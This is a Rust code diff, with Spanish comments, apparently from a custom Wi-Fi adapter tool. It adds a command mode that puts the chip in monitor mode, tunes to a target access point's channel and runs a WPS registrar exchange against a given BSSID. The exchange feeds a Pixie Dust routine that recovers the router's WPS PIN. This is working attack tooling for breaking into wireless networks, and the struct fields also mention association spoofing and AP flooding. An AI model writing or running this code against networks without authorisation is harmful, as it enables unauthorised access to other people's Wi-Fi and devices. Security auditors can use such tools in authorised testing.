@@ -1606,6 +1606,8 @@ struct WpsAttemptReport {
     inconclusive: Option<String>,
     /// PIN probado de este intento; se reporta cuando M4+M6 lo confirman.
     pin: Option<[u8; 8]>,
+    /// Pixie live recuperó el PIN (solo ruta registrador); false en enrollee.
+    pixie_ok: bool,
 }
 
 impl WpsAttemptReport {
@@ -2449,6 +2451,7 @@ fn wps_registrar_attempt(
         match pixie_recover_pin(&auth, &pke, &pkr, &h1, &h2, &es1, &es2) {
             Some(pin) => {
                 rep.pin = Some(pin);
+                rep.pixie_ok = true;
                 println!("AIC_WPS_REG pixie_pin={}", wps_mask(&pin));
             }
             None => rep.inconclusive = Some("pixie no match".into()),
@@ -3948,6 +3951,79 @@ fn main() {
                 loop_token, attempts, reason
             );
         }
+        return;
+    }
+
+    if md == "aic_wps_registrar" {
+        let bssid = std::env::args().nth(2).and_then(|s| parse_mac(&s));
+        let Some(bssid) = bssid else {
+            println!("usage: aic_fw.exe aic_wps_registrar <BSSID> <freq> <ssid_hex> <pin8> [step_timeout_ms]");
+            return;
+        };
+        let freq: u16 = std::env::args().nth(3).and_then(|s| s.parse().ok()).unwrap_or(2412);
+        let ssid_hex = std::env::args().nth(4).unwrap_or_default();
+        let ssid_bytes: Vec<u8> = (0..ssid_hex.len() / 2)
+            .filter_map(|i| u8::from_str_radix(ssid_hex.get(i * 2..i * 2 + 2)?, 16).ok())
+            .collect();
+        let pin_raw = std::env::args().nth(5).unwrap_or_else(|| "12345670".to_string());
+        let step_timeout_ms: u64 = std::env::args().nth(6).and_then(|s| s.parse().ok()).unwrap_or(15000);
+        let pin_digits: Vec<u32> = pin_raw.chars().filter_map(|c| c.to_digit(10)).collect();
+        if pin_digits.len() != 8 || ssid_bytes.is_empty() || step_timeout_ms < 1000 {
+            println!("AIC_WPS_REG_RESULT error=arg_inv pin={} ssid_len={}", pin_raw, ssid_bytes.len());
+            return;
+        }
+        let mut pin = [0u8; 8];
+        for (i, d) in pin_digits.iter().enumerate() {
+            pin[i] = b'0' + *d as u8;
+        }
+        use rand::RngCore;
+        let mut rng = rand::thread_rng();
+        let Some((mon_vif, chip_mac)) = bring_up_mac(&h, &mut buf, VIF_MON, None, "MM_ADD_IF(mon_wpsreg)") else {
+            println!("ERROR: no se pudo crear la vif monitor (WinUSB/driver)");
+            std::process::exit(3);
+        };
+        let band: u8 = if freq > 3000 { 1 } else { 0 };
+        let mut chp: Vec<u8> = vec![band, 0];
+        chp.extend_from_slice(&freq.to_le_bytes());
+        chp.extend_from_slice(&freq.to_le_bytes());
+        chp.extend_from_slice(&0u16.to_le_bytes());
+        chp.push(20); chp.push(0); chp.push(0);
+        let _ = send_c(&h, &mut buf, "MM_SET_CHANNEL", MM_SET_CHANNEL_REQ, TASK_MM, &chp, MM_SET_CHANNEL_REQ + 1, 2000);
+        let prime = dh_prime();
+        let privk = loop {
+            let mut rb = [0u8; 192];
+            rng.fill_bytes(&mut rb);
+            let v = num_bigint::BigUint::from_bytes_be(&rb);
+            if v >= num_bigint::BigUint::from(2u32) && v < prime { break v; }
+        };
+        let link = WpsLink {
+            vif: mon_vif,
+            bssid,
+            sta: chip_mac,
+            ssid: ssid_bytes,
+            rsn_ie: None,
+            freq,
+            stale: false,
+            assocspoof: false,
+            flood_ap: false,
+            pbc: false,
+            assoc_ie: Vec::new(),
+            privk,
+        };
+        println!("AIC_WPS_REG start bssid={} freq={} sta={} pixie=1", mac_str(&bssid), freq, mac_str(&chip_mac));
+        let rep = wps_registrar_attempt(&h, &link, &pin, Duration::from_millis(step_timeout_ms));
+        let pixie_pin = if rep.pixie_ok {
+            rep.pin.map(|p| String::from_utf8_lossy(&p[..]).into_owned()).unwrap_or_else(|| "none".to_string())
+        } else {
+            "none".to_string()
+        };
+        println!(
+            "AIC_WPS_REG_RESULT assoc={:?} m1={} m2={} m3={} m4={} m5={} m6={} m7={} pixie_pin={} pixie_none={} inconclusive={:?} cancelled={}",
+            rep.assoc_status, rep.m1, rep.m2, rep.m3, rep.m4, rep.m5, rep.m6, rep.m7,
+            pixie_pin,
+            if rep.pixie_ok { "no".to_string() } else { "sin_m7".to_string() },
+            rep.inconclusive, rep.cancelled
+        );
         return;
     }
 
